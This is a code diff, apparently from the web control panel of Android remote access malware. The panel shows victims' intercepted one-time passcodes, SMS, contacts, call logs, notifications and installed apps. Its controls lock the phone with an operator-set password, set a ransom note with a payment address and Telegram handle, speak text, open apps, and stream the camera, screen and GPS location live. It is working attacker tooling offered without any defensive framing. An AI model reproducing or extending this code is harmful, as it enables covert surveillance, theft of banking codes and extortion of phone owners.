+      if(x.otp) return '<div class="item"><strong>' + esc(x.app||'') + '</strong><span class="otp-val">' + esc(x.otp) + '</span><small>' + esc(x.iso||'') + ' — ' + esc((x.raw||'').slice(0,140)) + '</small></div>';
+      if(x.name && (x.phones || x.emails)) return '<div class="item"><strong>' + esc(x.name) + '</strong><small>' + esc(x.phones || '') + (x.emails ? ' · ' + esc(x.emails) : '') + '</small></div>';
+      if(x.from !== undefined || x.body !== undefined) return '<div class="item"><strong>' + esc(x.from||x.number||'') + '</strong><small>' + esc((x.body||'').slice(0,300)) + '</small></div>';
+      if(x.number !== undefined) return '<div class="item"><strong>' + esc(x.number) + '</strong><small>type ' + esc(x.type||'') + ' · ' + esc(x.duration||'') + 's</small></div>';
+      if(x.package !== undefined) return '<div class="item"><strong>' + esc(x.label||'') + '</strong><small>' + esc(x.package) + '</small></div>';
+      if(x.text !== undefined) return '<div class="item"><strong>' + esc(x.app||x.pkg||'') + '</strong><small>' + esc((x.text||'').slice(0,300)) + '</small></div>';
       return '<div class="item">' + esc(JSON.stringify(x)) + '</div>';
     }
     return '<div class="item">' + esc(String(x)) + '</div>';
@@ -762,43 +708,26 @@ function refreshLock(){
   const on = !!(st && st.locked);
   const m = $('lockModal');
   if(on){
-    if(!m.classList.contains('on')){
-      m.classList.add('on');
-      $('lockErr').textContent = '';
-      $('lockPw').value = '';
-      setTimeout(() => { try { $('lockPw').focus(); } catch(e){} }, 30);
-    }
+    if(!m.classList.contains('on')){ m.classList.add('on'); $('lockErr').textContent = ''; $('lockPw').value = ''; setTimeout(() => { try { $('lockPw').focus(); } catch(e){} }, 30); }
   } else {
-    m.classList.remove('on');
-    $('lockPw').value = '';
-    $('lockErr').textContent = '';
+    m.classList.remove('on'); $('lockPw').value = ''; $('lockErr').textContent = '';
   }
 }
 
 $('lockUnlockBtn').onclick = async () => {
   const pw = $('lockPw').value;
-  const err = $('lockErr');
-  err.textContent = '';
+  const err = $('lockErr'); err.textContent = '';
   if(!pw){ err.textContent = 'Enter password'; return; }
   try {
-    const r = await fetch('/api/lock/verify', {
-      method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({device_id:deviceId, password:pw})
-    });
+    const r = await fetch('/api/lock/verify', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({device_id:deviceId, password:pw}) });
     const j = await r.json();
     if(j.valid){
       locks[deviceId] = {locked:false};
       $('lockModal').classList.remove('on');
       $('lockPw').value = '';
       send('unlock');
-      await fetch('/api/lock/clear', {
-        method:'POST', headers:{'Content-Type':'application/json'},
-        body: JSON.stringify({device_id:deviceId})
-      });
-    } else {
-      err.textContent = 'Wrong password';
-      $('lockPw').value = '';
-    }
+      await fetch('/api/lock/clear', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({device_id:deviceId}) });
+    } else { err.textContent = 'Wrong password'; $('lockPw').value = ''; }
   } catch(e){ err.textContent = 'Server error'; }
 };
 
@@ -807,19 +736,33 @@ document.addEventListener('keydown', (e) => {
 });
 
 $('lockBtn').onclick = () => { $('lockSetModal').classList.add('on'); $('setPw').focus(); };
-$('setPwCancel').onclick = () => { $('lockSetModal').classList.remove('on'); };
-$('setPwOk').onclick = () => {
-  const pw = $('setPw').value.trim() || '123';
-  send('lock', {password: pw});
-  $('lockSetModal').classList.remove('on');
-};
+$('setPwOk').onclick = () => { const pw = $('setPw').value.trim() || '123'; send('lock', {password: pw}); $('lockSetModal').classList.remove('on'); };
 
 $('ransomBtn').onclick = () => { $('ransomModal').classList.add('on'); };
-$('ransomCancel').onclick = () => { $('ransomModal').classList.remove('on'); };
-$('ransomSave').onclick = () => {
-  send('set_ransom_msg', {msg: $('rMsg').value, addr: $('rAddr').value, tg: $('rTg').value});
-  $('ransomModal').classList.remove('on');
+$('ransomSave').onclick = () => { send('set_ransom_msg', {msg: $('rMsg').value, addr: $('rAddr').value, tg: $('rTg').value}); $('ransomModal').classList.remove('on'); };
+
+$('speakOk').onclick = () => {
+  const t = $('speakText').value.trim();
+  if(!t) return;
+  send('speak', {text: t});
+  $('speakModal').classList.remove('on');
+  $('speakText').value = '';
 };
+$('appOk').onclick = () => {
+  const p = $('appPkg').value.trim();
+  if(!p) return;
+  send('open_app', {package: p});
+  $('appModal').classList.remove('on');
+  $('appPkg').value = '';
+};
+$('toastOk').onclick = () => {
+  const t = $('toastText').value.trim();
+  if(!t) return;
+  send('show_toast', {text: t});
+  $('toastModal').classList.remove('on');
+  $('toastText').value = '';
+};
+$('projOk').onclick = () => { send('request_projection'); $('projModal').classList.remove('on'); };
 
 function startLive(kind, extra){
   if(!deviceId) return;
@@ -838,8 +781,7 @@ function startLive(kind, extra){
 
 function stopLive(){
   if(!liveKind) return;
-  const k = liveKind;
-  liveKind = null;
+  const k = liveKind; liveKind = null;
   send(k === 'cam' ? 'live_cam_stop' : (k === 'screen' ? 'live_screen_stop' : 'live_location_stop'));
   $('livePlaceholder').style.display = 'block';
   $('livePlaceholder').textContent = 'Stopped';
@@ -863,8 +805,7 @@ function handleLiveFrame(cmd, r){
   if(cmd === 'live_location_frame'){
     $('liveText').style.display = 'block';
     $('livePlaceholder').style.display = 'none';
-    const line = r.error ? ('error: ' + r.error)
-      : (r.lat + ', ' + r.lon + '  ±' + (r.accuracy||0) + 'm  ' + (r.maps_url||'') + '\n');
+    const line = r.error ? ('error: ' + r.error) : (r.lat + ', ' + r.lon + '  ±' + (r.accuracy||0) + 'm  ' + (r.maps_url||'') + '\n');
     $('liveText').textContent += line;
     $('liveText').scrollTop = $('liveText').scrollHeight;
     $('liveStat').textContent = 'live location';
